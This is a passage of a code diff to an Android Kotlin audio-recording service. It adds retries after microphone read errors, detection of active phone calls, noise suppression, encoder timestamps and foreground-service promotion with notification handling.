+                    scheduleMicYieldRetry(initialDelayMs = 10_000L, reasonLabel = reasonLabel)
+                } else {
+                    recordStopEvent("AUTO_HW_ERROR", "AudioRecord read interrupted; auto-retrying")
+                    scheduleMicYieldRetry(initialDelayMs = 5_000L, reasonLabel = reasonLabel)
+                }
             }
             return true
         }
@@ -2319,12 +2530,13 @@ class AudioRecordService : Service() {
     private fun silencePositiveThreshold(): Int =
         ((silenceThresholdDb + 100.0) - 18.0).toInt().coerceIn(5, 85)
 
-    private fun recordingLoop() {
+    private fun recordingLoop(activeRecord: AudioRecord) {
         var chunkBytes = BYTE_RATE * chunkDurationSeconds  // bytes per chunk
         val readBuffer = ByteArray(4096)
         var chunkBuffer = ByteArray(chunkBytes)
         var chunkPos = 0
         var consecutiveSilentChunks = 0
+        var consecutiveReadErrors = 0
         var partialDispatched = false
         var lastMicCheckMs = 0L
 
@@ -2341,9 +2553,13 @@ class AudioRecordService : Service() {
                     }
                 }
 
-                val bytesRead = audioRecord?.read(readBuffer, 0, readBuffer.size) ?: -1
+                val bytesRead = activeRecord.read(readBuffer, 0, readBuffer.size)
 
                 if (bytesRead > 0) {
+                    consecutiveReadErrors = 0
+                    if (isNoiseSuppressionEnabled) {
+                        noiseProcessor.processInPlace(readBuffer, bytesRead, true)
+                    }
                     // Copy bytes into chunk buffer
                     val bytesToCopy = minOf(bytesRead, chunkBytes - chunkPos)
                     System.arraycopy(readBuffer, 0, chunkBuffer, chunkPos, bytesToCopy)
@@ -2382,12 +2598,16 @@ class AudioRecordService : Service() {
                         checkStorage()
                     }
                 } else if (bytesRead < 0) {
-                    sendLog("AudioRecord read error: $bytesRead")
-                    // Check if another app took the mic
-                    if (checkMicConflictAndYield()) {
+                    consecutiveReadErrors++
+                    sendLog("AudioRecord read error: $bytesRead (#$consecutiveReadErrors)")
+                    // Check if another app or cellular call took the mic, or HAL read died
+                    if (checkMicConflictAndYield(fromReadError = true, consecutiveReadErrors = consecutiveReadErrors)) {
                         break
                     }
                     Thread.sleep(100)
+                } else {
+                    // bytesRead == 0: avoid tight CPU spin if driver yields zero bytes
+                    Thread.sleep(20)
                 }
 
             } catch (e: InterruptedException) {
@@ -2464,6 +2684,22 @@ class AudioRecordService : Service() {
             // Ignore
         }
         return "SPK"
+    }
+
+    private fun isCellularCallActive(): Boolean {
+        return try {
+            val am = getSystemService(Context.AUDIO_SERVICE) as? AudioManager
+            val mode = am?.mode ?: AudioManager.MODE_NORMAL
+            mode == AudioManager.MODE_IN_CALL ||
+                mode == AudioManager.MODE_RINGTONE ||
+                isPhoneInCall()
+        } catch (_: Exception) {
+            false
+        }
+    }
+
+    private fun isMicContentionActive(): Boolean {
+        return isMicUsedByExternalApp() || isCellularCallActive()
     }
 
     private fun isMicUsedByExternalApp(): Boolean {
@@ -2685,12 +2921,14 @@ class AudioRecordService : Service() {
                                     val bytesToFeed = minOf(effectiveSize - inputOffset, capacity)
 
                                     if (bytesToFeed > 0) {
+                                        val ptsUs = (inputOffset.toLong() * 1_000_000L) / BYTE_RATE
                                         inputBuffer.clear()
                                         inputBuffer.put(effectivePcm, inputOffset, bytesToFeed)
                                         inputOffset += bytesToFeed
-                                        codec.queueInputBuffer(inputBufferIndex, 0, bytesToFeed, 0, 0)
+                                        codec.queueInputBuffer(inputBufferIndex, 0, bytesToFeed, ptsUs, 0)
                                     } else {
-                                        codec.queueInputBuffer(inputBufferIndex, 0, 0, 0, MediaCodec.BUFFER_FLAG_END_OF_STREAM)
+                                        val eosPtsUs = (inputOffset.toLong() * 1_000_000L) / BYTE_RATE
+                                        codec.queueInputBuffer(inputBufferIndex, 0, 0, eosPtsUs, MediaCodec.BUFFER_FLAG_END_OF_STREAM)
                                         isEOS = true
                                     }
                                 }
@@ -2879,6 +3117,44 @@ class AudioRecordService : Service() {
             }
             val manager = getSystemService(NotificationManager::class.java)
             manager.createNotificationChannel(channel)
+        }
+    }
+
+    private fun promoteForegroundMode(requiresMic: Boolean, statusText: String): Boolean {
+        if (requiresMic && isMicForegroundPromoted && Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+            return true
+        }
+        val notification = buildNotification(statusText)
+        return try {
+            val fgType = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+                if (requiresMic) {
+                    ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE or ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC
+                } else {
+                    ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC
+                }
+            } else if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC
+            } else {
+                0
+            }
+            ServiceCompat.startForeground(this, NOTIFICATION_ID, notification, fgType)
+            isMicForegroundPromoted = requiresMic
+            true
+        } catch (e: SecurityException) {
+            if (!requiresMic) isMicForegroundPromoted = false
+            sendLog("⚠️ Foreground mode (${if (requiresMic) "MIC" else "DATA_SYNC"}) denied: ${e.message}")
+            false
+        } catch (e: Exception) {
+            if (!requiresMic) isMicForegroundPromoted = false
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S &&
+                e is android.app.ForegroundServiceStartNotAllowedException
+            ) {
+                sendLog("⚠️ OS denied foreground start from background: ${e.message}")
+                false
+            } else {
+                sendLog("⚠️ startForeground warning: ${e.message}")
+                false
+            }
         }
     }
 
